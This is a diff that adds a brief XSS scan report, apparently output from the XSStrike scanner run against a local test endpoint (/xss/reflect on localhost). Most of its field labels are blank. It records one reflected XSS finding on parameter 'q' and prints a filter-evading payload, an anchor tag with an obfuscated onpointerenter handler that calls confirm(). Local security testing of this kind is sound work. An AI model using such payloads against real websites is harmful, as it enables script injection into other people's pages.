@@ -1,0 +1,25 @@
+XSS
+============================================================
+
+ 1 
+
+:
+  Unknown: 1 
+
+:
+  /xss/reflect: 1 
+
+:
+------------------------------------------------------------
+
+ #1
+  URL: /xss/reflect
+  : http://localhost:8888/xss/reflect
+  : q
+  Payload: <a%0dOnpOintErEntER%0a=%0aconfirm()//v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 45
+
